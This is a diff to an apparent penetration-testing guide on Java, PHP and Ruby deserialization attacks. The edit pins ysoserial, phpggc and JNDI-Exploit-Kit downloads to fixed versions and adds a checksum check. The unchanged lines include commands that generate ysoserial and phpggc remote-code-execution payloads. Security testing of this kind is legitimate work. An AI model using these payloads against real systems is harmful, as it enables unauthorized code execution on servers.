@@ -54,7 +54,8 @@ Endpoints: /remoting/, /invoker/, /jmx-console/, /wls-wsat/
 ### Phase 1 — Java Deserialization (ysoserial)
 ```bash
 # Install ysoserial
-wget https://github.com/frohoff/ysoserial/releases/latest/download/ysoserial-all.jar
+wget https://github.com/frohoff/ysoserial/releases/download/v0.0.6/ysoserial-all.jar
+echo '2c9bddd6a1a4ec66c1078ea97dacb61eb66d1c41aec7b6d21e3c72214ce170f1  ysoserial-all.jar' | sha256sum -c -
 
 # Generate OOB detection payload
 java -jar ysoserial-all.jar CommonsCollections6 \
@@ -80,7 +81,7 @@ grep -r "unserialize(" --include="*.php" .
 # If error changes → deserialization confirmed
 
 # Craft gadget chain using phpggc
-git clone https://github.com/ambionics/phpggc
+git clone https://github.com/ambionics/phpggc && git -C phpggc checkout f8aebde3a1abb88b02042fd12a71b4c61d6cfe2c
 php phpggc -l  # list chains
 php phpggc Laravel/RCE5 system id | base64
 ```
@@ -165,7 +166,7 @@ grep -r "Marshal.load\|Marshal.restore" --include="*.rb" .
 interactsh-client -v -n 5
 
 # JNDI exploit kit
-git clone https://github.com/pimps/JNDI-Exploit-Kit
+git clone https://github.com/pimps/JNDI-Exploit-Kit && git -C JNDI-Exploit-Kit checkout ba55fdc41c46648bf16428c6c61d1341b7bdb805
 ```
 
 ---
